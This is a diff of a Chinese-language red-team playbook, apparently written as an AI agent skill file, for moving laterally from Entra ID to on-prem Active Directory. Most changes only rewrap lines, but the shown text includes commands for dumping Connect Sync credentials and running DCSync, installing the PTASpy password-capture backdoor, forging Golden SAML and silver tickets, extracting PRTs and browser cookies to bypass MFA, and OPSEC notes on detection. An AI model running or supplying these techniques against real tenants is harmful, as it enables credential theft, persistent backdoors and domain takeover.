@@ -10,16 +10,23 @@ metadata:
 
 > 放弃之前，先谷歌一下如何解决这个问题。
 
-在现代企业环境中，Azure/Entra ID 与本地 Active Directory 之间的混合身份架构极为普遍。这种架构在提供便利的同时，也创造了独特的攻击面——攻击者一旦控制了云端身份（Entra ID），便可借助同步服务、信任关系和凭据桥接机制穿越到本地 AD 环境，反之亦然。Cloud-to-OnPrem 横向移动是红队评估中最关键的攻击阶段之一，也是防御方最容易忽视的盲区。
+在现代企业环境中，Azure/Entra ID 与本地 Active Directory
+之间的混合身份架构极为普遍。这种架构在提供便利的同时，也创造了独特的攻击面——攻击者一旦控制了云端身份（Entra
+ID），便可借助同步服务、信任关系和凭据桥接机制穿越到本地 AD 环境，反之亦然。Cloud-to-OnPrem
+横向移动是红队评估中最关键的攻击阶段之一，也是防御方最容易忽视的盲区。
 
-**核心要点**：混合身份架构中的每一个同步组件（Connect Sync、Cloud Sync、PTA Agent、Federation）都是潜在的横向移动桥梁。攻击者需要首先识别目标使用的混合身份架构类型，然后选择对应的横向技术。
+**核心要点**：混合身份架构中的每一个同步组件（Connect Sync、Cloud Sync、PTA
+Agent、Federation）都是潜在的横向移动桥梁。攻击者需要首先识别目标使用的混合身份架构类型，然后选择对应的横向技术。
 
 ## 深入参考
 
 识别到具体攻击集群后，加载对应参考文档获取完整技术细节：
 
-- 身份同步类攻击（Connect Sync/Cloud Sync/PTA/Federation/Domain Services/Arc） → 读 [references/identity-sync-attacks.md](references/identity-sync-attacks.md)
-- 令牌与凭据类攻击（PRT/Certificate/Cookie/Seamless SSO/Cloud Kerberos Trust/Exchange Hybrid） → 读 [references/token-credential-attacks.md](references/token-credential-attacks.md)
+- 身份同步类攻击（Connect Sync/Cloud Sync/PTA/Federation/Domain Services/Arc） → 读
+  [references/identity-sync-attacks.md](references/identity-sync-attacks.md)
+- 令牌与凭据类攻击（PRT/Certificate/Cookie/Seamless SSO/Cloud Kerberos Trust/Exchange
+  Hybrid） → 读
+  [references/token-credential-attacks.md](references/token-credential-attacks.md)
 
 ## 横向移动决策树
 
@@ -99,7 +106,9 @@ metadata:
 
 ### Connect Sync 凭据提取
 
-Azure AD Connect Sync 在安装服务器上创建 `MSOL_<installationID>` 账户，该账户拥有本地 AD 的 DCSync（目录复制）权限。凭据以 DPAPI 加密方式存储在本地 SQL 数据库 `ADSync.mdf` 中。攻击者控制 Connect Sync 服务器后，可提取 MSOL 账户密码执行 DCSync 获取全域哈希。
+Azure AD Connect Sync 在安装服务器上创建 `MSOL_<installationID>` 账户，该账户拥有本地 AD 的
+DCSync（目录复制）权限。凭据以 DPAPI 加密方式存储在本地 SQL 数据库 `ADSync.mdf` 中。攻击者控制 Connect Sync
+服务器后，可提取 MSOL 账户密码执行 DCSync 获取全域哈希。
 
 ```powershell
 # 提取 Connect Sync 存储的凭据
@@ -116,7 +125,8 @@ Invoke-Mimikatz -Command '"lsadump::dcsync /user:domain\krbtgt /domain:domain.lo
 
 ### Cloud Sync gMSA 凭据提取
 
-Cloud Sync 使用 `provAgentgMSA` 组托管服务账户（gMSA），默认拥有 DCSync 权限。gMSA 密码通常仅允许 DC 机器账户读取。攻击者需先获取 DC 机器账户哈希，然后以其身份读取 gMSA 密码。
+Cloud Sync 使用 `provAgentgMSA` 组托管服务账户（gMSA），默认拥有 DCSync 权限。gMSA 密码通常仅允许 DC
+机器账户读取。攻击者需先获取 DC 机器账户哈希，然后以其身份读取 gMSA 密码。
 
 ```powershell
 # 枚举 gMSA 账户
@@ -129,7 +139,8 @@ ConvertTo-NTHash -Password $decodedpwd.SecureCurrentPassword
 
 ### PTA Agent 后门
 
-Pass-through Authentication Agent 从 Azure AD 队列中获取加密凭据并在本地 AD 验证。攻击者控制 PTA 服务器后，可安装后门拦截所有明文密码并允许任意密码通过验证（类似 Skeleton Key 攻击）。
+Pass-through Authentication Agent 从 Azure AD 队列中获取加密凭据并在本地 AD 验证。攻击者控制 PTA
+服务器后，可安装后门拦截所有明文密码并允许任意密码通过验证（类似 Skeleton Key 攻击）。
 
 ```powershell
 # 安装 PTASpy 后门
@@ -144,7 +155,8 @@ Remove-AADIntPTASpy
 
 ### Federation / Golden SAML
 
-AD FS 使用 Token Signing 证书签名 SAML Response。攻击者提取该私钥后可伪造任意用户的 SAML 令牌（Golden SAML），绕过密码和 MFA 认证。证书不会自动轮换，且修改用户密码不影响已生成的 SAML。
+AD FS 使用 Token Signing 证书签名 SAML Response。攻击者提取该私钥后可伪造任意用户的 SAML 令牌（Golden
+SAML），绕过密码和 MFA 认证。证书不会自动轮换，且修改用户密码不影响已生成的 SAML。
 
 ```powershell
 # 从 AD FS 服务器导出 Token Signing 证书
@@ -155,11 +167,13 @@ python shimit.py -idp http://adfs.domain.com/adfs/services/trust -pk key.pem -c 
 
 ### Domain Services
 
-Microsoft Entra Domain Services 在 Azure 中部署托管 AD。`AAD DC Administrators` 组成员在域内 VM 上拥有本地管理员权限。攻击者只需将用户加入该组即可通过 RDP 接管域内所有 VM。
+Microsoft Entra Domain Services 在 Azure 中部署托管 AD。`AAD DC Administrators` 组成员在域内
+VM 上拥有本地管理员权限。攻击者只需将用户加入该组即可通过 RDP 接管域内所有 VM。
 
 ### Arc GPO 部署脚本注入
 
-Azure Arc 通过 GPO 部署脚本将服务器接入 Azure，Service Principal 密钥使用 DPAPI-NG 加密存储在网络共享中。攻击者创建或控制 AD 机器账户后即可解密该密钥，以 Service Principal 身份访问 Azure。
+Azure Arc 通过 GPO 部署脚本将服务器接入 Azure，Service Principal 密钥使用 DPAPI-NG
+加密存储在网络共享中。攻击者创建或控制 AD 机器账户后即可解密该密钥，以 Service Principal 身份访问 Azure。
 
 ```powershell
 # 使用机器账户 TGT 解密 SP 密钥
@@ -172,7 +186,9 @@ $ebs = [DpapiNgUtil]::UnprotectBase64($encryptedSecret)
 
 ### Pass the PRT
 
-Primary Refresh Token（PRT）是 Azure AD 设备上的长生命周期刷新令牌，类似于 Kerberos TGT。PRT 及其 Session Key 缓存在 LSASS 的 CloudAP 插件中。无 TPM 设备上可直接从内存提取；有 TPM 设备上可通过 BrowserCore COM 接口或 WAM API 间接获取 PRT Cookie。
+Primary Refresh Token（PRT）是 Azure AD 设备上的长生命周期刷新令牌，类似于 Kerberos TGT。PRT 及其
+Session Key 缓存在 LSASS 的 CloudAP 插件中。无 TPM 设备上可直接从内存提取；有 TPM 设备上可通过 BrowserCore
+COM 接口或 WAM API 间接获取 PRT Cookie。
 
 ```powershell
 # 从 LSASS 提取 PRT 和 Session Key（无 TPM）
@@ -190,7 +206,8 @@ roadtx prt -a renew --prt <PRT> --prt-sessionkey <clear_key>
 roadtx browserprtauth
 ```
 
-**非管理员路径**：通过 BrowserCore COM（`RequestAADRefreshToken.exe`）或 ROADtoken 在用户级别获取 PRT Cookie。
+**非管理员路径**：通过 BrowserCore COM（`RequestAADRefreshToken.exe`）或 ROADtoken 在用户级别获取
+PRT Cookie。
 
 ### Pass the Certificate
 
@@ -205,7 +222,8 @@ Main.py --usercert user.pfx --certpass <pass> --remoteip <target_ip>
 
 ### Pass the Cookie
 
-从浏览器提取 Azure 认证 Cookie（`ESTSAUTH`、`ESTSAUTHPERSISTENT`），使用 DPAPI 解密后注入浏览器即可绕过 MFA 直接访问 Azure 资源。
+从浏览器提取 Azure 认证 Cookie（`ESTSAUTH`、`ESTSAUTHPERSISTENT`），使用 DPAPI 解密后注入浏览器即可绕过
+MFA 直接访问 Azure 资源。
 
 ```powershell
 # 使用 Mimikatz 提取 Chrome Cookie
@@ -215,7 +233,8 @@ mimikatz.exe privilege::debug log "dpapi::chrome /in:%localappdata%\google\chrom
 
 ### Seamless SSO 银票
 
-Seamless SSO 在 AD 中创建 `AZUREADSSOACC$` 计算机账户，其密码永不更换且以明文发送给 Entra ID。攻击者获取该账户哈希后可为任意同步用户伪造 Kerberos 银票访问云端资源。
+Seamless SSO 在 AD 中创建 `AZUREADSSOACC$` 计算机账户，其密码永不更换且以明文发送给 Entra
+ID。攻击者获取该账户哈希后可为任意同步用户伪造 Kerberos 银票访问云端资源。
 
 ```bash
 # 提取 AZUREADSSOACC$ 哈希
@@ -230,7 +249,9 @@ mimikatz.exe "kerberos::golden /user:<target> /sid:<domain_SID> /id:<RID> /domai
 
 ### Cloud Kerberos Trust
 
-当环境启用 Cloud Kerberos Trust 时，Entra ID 可为 AD 用户签发 Partial TGT。攻击者拥有 Global Admin 权限后，可通过 Sync API 修改混合用户的 `onPremisesSID` 指向高权限 AD 账户（如 MSOL 同步账户），然后获取 Partial TGT 并在 DC 上换取 Full TGT，最终执行 DCSync。
+当环境启用 Cloud Kerberos Trust 时，Entra ID 可为 AD 用户签发 Partial TGT。攻击者拥有 Global Admin
+权限后，可通过 Sync API 修改混合用户的 `onPremisesSID` 指向高权限 AD 账户（如 MSOL 同步账户），然后获取 Partial
+TGT 并在 DC 上换取 Full TGT，最终执行 DCSync。
 
 ```bash
 # 修改混合用户的 on-prem SID 指向目标账户
@@ -245,7 +266,10 @@ secretsdump.py 'DOMAIN/<TargetSAM>$@<DC_IP>' -hashes :<NTLM_hash>
 
 ### Exchange Hybrid 模拟
 
-旧版 Exchange Hybrid 设计中，本地 Exchange 可使用与 Exchange Online 相同的 Entra 应用身份。攻击者从 Exchange 服务器提取 Hybrid 证书私钥后，可通过 ACS Actor Token 模拟任意用户访问 Exchange Online 和 SharePoint/OneDrive。`graph.windows.net` 的模拟路径已被修补，但 Exchange/SharePoint 模拟在未完成身份分离迁移的环境中仍然有效。
+旧版 Exchange Hybrid 设计中，本地 Exchange 可使用与 Exchange Online 相同的 Entra 应用身份。攻击者从
+Exchange 服务器提取 Hybrid 证书私钥后，可通过 ACS Actor Token 模拟任意用户访问 Exchange Online 和
+SharePoint/OneDrive。`graph.windows.net` 的模拟路径已被修补，但 Exchange/SharePoint
+模拟在未完成身份分离迁移的环境中仍然有效。
 
 ### 本地云凭据提取
 
@@ -315,13 +339,17 @@ Invoke-AADIntReconAsOutsider -Domain <domain> | Format-Table
 ## 操作安全（OPSEC）
 
 - **PTA 后门**：PTASpy 以 DLL 注入方式工作，重启服务后失效；在 `C:\PTASpy` 创建文件夹会留下文件系统痕迹
-- **Connect Sync 凭据提取**：`Get-AADIntSyncCredentials` 需要本地管理员权限访问 SQL 数据库，操作本身不产生网络日志
+- **Connect Sync 凭据提取**：`Get-AADIntSyncCredentials` 需要本地管理员权限访问 SQL
+  数据库，操作本身不产生网络日志
 - **Golden SAML**：Token Signing 证书不自动轮换，攻击者可长期伪造令牌；检测需监控 AD FS 证书导出事件
-- **PRT 提取**：`sekurlsa::cloudap` 需要 SYSTEM 权限访问 LSASS，会触发 EDR/Sysmon 的 LSASS 访问告警
+- **PRT 提取**：`sekurlsa::cloudap` 需要 SYSTEM 权限访问 LSASS，会触发 EDR/Sysmon 的 LSASS
+  访问告警
 - **Seamless SSO 银票**：`AZUREADSSOACC$` 密码永不更换，一次提取后攻击者可无限期伪造银票
 - **Cloud Kerberos Trust**：修改用户 onPremisesSID 会被下次同步周期自动还原，但攻击窗口足够完成 DCSync
-- **Password Writeback**：修改 AD 用户密码会产生 Entra ID 审计日志；`adminCount=1` 的用户（Domain Admins 等）不受影响
-- **GuardDuty 等效**：Azure 中对应的检测服务为 Microsoft Defender for Identity 和 Microsoft Sentinel，监控 DCSync、异常 Kerberos 票据请求等
+- **Password Writeback**：修改 AD 用户密码会产生 Entra ID 审计日志；`adminCount=1` 的用户（Domain
+  Admins 等）不受影响
+- **GuardDuty 等效**：Azure 中对应的检测服务为 Microsoft Defender for Identity 和 Microsoft
+  Sentinel，监控 DCSync、异常 Kerberos 票据请求等
 
 ## 交叉引用
 
